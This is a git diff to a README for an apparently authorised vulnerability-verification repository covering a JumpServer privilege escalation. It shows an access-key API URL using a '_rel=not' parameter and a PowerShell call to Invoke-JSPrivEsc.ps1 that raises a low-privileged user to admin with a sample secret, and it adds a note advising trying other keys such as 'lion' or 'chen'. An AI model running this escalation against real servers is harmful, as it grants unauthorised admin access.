@@ -141,7 +141,7 @@ This repository provides a controlled vulnerability verification workflow for au
 ```text
 http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=create
 ```
-2. Use the following command to escalate a low-user privilege to `admin`
+2. Use the following command to escalate a low-privileged user to `admin`
 ```powershell
 .\Invoke-JSPrivEsc.ps1 `
         -JumpServerUrl "http://JUMPSERVER_ADDRESS" `
@@ -149,6 +149,10 @@ http://JUMPSERVER_ADDRESS/api/v1/authentication/access-keys/?_rel=not&action=cre
         -AccessKeySecret "SECRET" ` #(ex. upe8ME9pAa3UyhiFXwzXH2Aou1rRjklfYPfU)
         -TargetUsername "Target_LOW_Privileged_ACCOUNT"
 ```
+
+> [!NOTE]
+> IF one SECRET and ID is not working use other ones, the best one should be lion or chen
+
 
 ### Test Environment
 
